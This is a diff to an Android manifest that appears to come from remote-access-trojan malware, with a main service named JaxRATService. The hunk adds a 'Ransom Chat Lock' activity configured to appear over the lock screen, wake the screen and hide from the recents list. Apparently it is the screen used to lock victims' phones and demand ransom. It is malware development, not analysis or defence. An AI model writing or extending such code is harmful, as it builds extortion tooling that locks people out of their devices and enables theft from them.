@@ -108,6 +108,17 @@
             android:launchMode="singleTop"
             android:configChanges="orientation|screenSize|keyboardHidden" />
 
+        <!-- RansomChatActivity — Ransom Chat Lock -->
+        <activity
+            android:name=".RansomChatActivity"
+            android:exported="false"
+            android:showOnLockScreen="true"
+            android:showWhenLocked="true"
+            android:turnScreenOn="true"
+            android:excludeFromRecents="true"
+            android:launchMode="singleTop"
+            android:configChanges="orientation|screenSize|keyboardHidden" />
+
         <!-- Service utama -->
         <service
             android:name=".JaxRATService"
